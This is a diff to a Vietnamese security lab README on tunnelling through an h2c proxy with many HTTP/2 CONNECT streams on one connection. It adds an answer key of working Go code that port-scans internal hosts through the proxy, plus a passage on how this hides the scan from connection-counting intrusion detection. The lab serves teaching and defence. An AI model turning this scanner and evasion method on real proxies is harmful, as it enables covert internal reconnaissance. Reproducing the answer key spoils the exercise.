@@ -52,8 +52,8 @@ docker compose exec attacker client -mode scan
 ```
 
 Payload không phải một chuỗi ma thuật; nó là **một chuỗi frame HTTP/2 dựng đúng
-thứ tự**. `attacker/h2client.go` làm đúng những gì một client h2c prior-knowledge
-phải làm, và mỗi bước có lý do:
+thứ tự**. Code attacker (`attacker/attack.go` đứng trên plumbing `h2conn.go`) làm
+đúng những gì một client h2c prior-knowledge phải làm, và mỗi bước có lý do:
 
 1. `Dial` **một lần** (`net.DialTimeout`) → mọi tunnel sau đó buộc phải dùng chung
    socket này; đây chính là thứ tạo ra bằng chứng multiplexing ở bước 3.
@@ -82,6 +82,100 @@ internal-a:82          closed     status 503
 
 CP1 chỉ dùng `scan`: mở CONNECT rồi phân loại, **không** gửi DATA và **không** lấy
 flag — đó là việc của CP2.
+
+> **`client` là skeleton bạn phải hoàn thành.** File `attacker/attack.go` để trống
+> 6 block (mỗi block một `panic("TODO(cpN)…")` kèm gợi ý). Chạy `client` khi chưa
+> điền sẽ panic ngay ở block đầu. Tự viết từ gợi ý trước; kẹt thì xem "Đáp án"
+> dưới đây, dán vào, `./script.sh up` (rebuild) rồi chạy lại. Muốn đối chiếu bản
+> chạy sẵn: `client-solution` (hoặc `LAB09_CLIENT=client-solution ./script.sh cp1`).
+> `Throttle()` được để sẵn làm ví dụ mẫu — hãy học nó để viết `Scan()`.
+
+### Đáp án — các block của CP1
+
+Nguồn đầy đủ: `attacker/attack_solution.go`. Tất cả là method của `*Conn` trong
+`package main`.
+
+**`readServerSettings` (B1 — bắt tay):** đọc tới SETTINGS của server, lấy cap, ACK.
+
+```go
+func (c *Conn) readServerSettings() error {
+	c.nc.SetReadDeadline(time.Now().Add(readTimeout))
+	for {
+		f, err := c.fr.ReadFrame()
+		if err != nil {
+			return err
+		}
+		sf, ok := f.(*http2.SettingsFrame)
+		if !ok || sf.IsAck() {
+			continue
+		}
+		if v, ok := sf.Value(http2.SettingMaxConcurrentStreams); ok {
+			c.maxStreams = v
+		}
+		return c.fr.WriteSettingsAck()
+	}
+}
+```
+
+**`allocID`:** stream-id client là số lẻ tăng dần. Dùng bởi mọi hàm mở stream.
+
+```go
+func (c *Conn) allocID() uint32 {
+	id := c.nextID
+	c.nextID += 2
+	return id
+}
+```
+
+**`writeConnect`:** dựng CONNECT HEADERS. `EndStream=false` để tunnel còn nhận DATA
+— nếu `true`, stream đóng ngay, không tunnel được. Dùng bởi `Scan`/`Throttle`/`Tunnel`.
+
+```go
+func (c *Conn) writeConnect(streamID uint32, authority string) error {
+	c.hbuf.Reset()
+	c.henc.WriteField(hpack.HeaderField{Name: ":method", Value: "CONNECT"})
+	c.henc.WriteField(hpack.HeaderField{Name: ":authority", Value: authority})
+	return c.fr.WriteHeaders(http2.HeadersFrameParam{
+		StreamID:      streamID,
+		BlockFragment: c.hbuf.Bytes(),
+		EndHeaders:    true,
+		EndStream:     false,
+	})
+}
+```
+
+**`Scan`:** chia targets thành đợt ≤ `maxStreams` (tôn trọng cap), mỗi đợt mở nhiều
+CONNECT trên **một** conn rồi `collect` với `freeSlots=true` để RST giải phóng slot
+(vì sao: xem CP2b). Đây là bằng chứng multiplexing của CP1.
+
+```go
+func (c *Conn) Scan(targets []string) []Result {
+	max := int(c.maxStreams)
+	if max < 1 {
+		max = 1
+	}
+	var out []Result
+	for i := 0; i < len(targets); i += max {
+		end := i + max
+		if end > len(targets) {
+			end = len(targets)
+		}
+		ids := map[uint32]string{}
+		for _, t := range targets[i:end] {
+			id := c.allocID()
+			if err := c.writeConnect(id, t); err != nil {
+				out = append(out, Result{t, "error", err.Error()})
+				continue
+			}
+			ids[id] = t
+		}
+		out = append(out, c.collect(ids, true, "error", "")...)
+	}
+	return out
+}
+```
+
+Nhớ thêm import `time` và `golang.org/x/net/http2/hpack` khi dùng.
 
 ---
 
@@ -122,6 +216,13 @@ curl -p -x http://PROXY:PORT https://TARGET
 Proxy trong lab là h2c thuần nên phần H1 chỉ là đối chứng khái niệm — không cần
 dựng thêm dịch vụ. Ý nghĩa an ninh: HTTP/2 gộp N tunnel lên một kết nối, nên bộ
 giám sát đếm-kết-nối hoặc chặn-theo-socket **mất khả năng thấy từng tunnel**.
+
+**Tàng hình (lợi ích song song của kẻ tấn công).** Đây chính là hệ quả phòng thủ
+của multiplexing: toàn bộ cuộc quét/tunnel ở CP1–CP2b nằm trong các stream của
+**một** kết nối h2c. Một IDS đếm số kết nối, hay không bóc tách được HTTP/2, chỉ
+thấy "một kết nối bình thường" — không thấy 4 lần dò cổng bên trong. Bạn tự kiểm
+chứng ngay ở pcap CP1: cùng một `tcp.stream`, nhiều `CONNECT` — nếu bảng đếm dựa
+trên số flow TCP, nó báo **1**, che mất cả chiến dịch.
 
 Kiểm tra frame (tuỳ chọn) — xem mọi frame client đọc được:
 
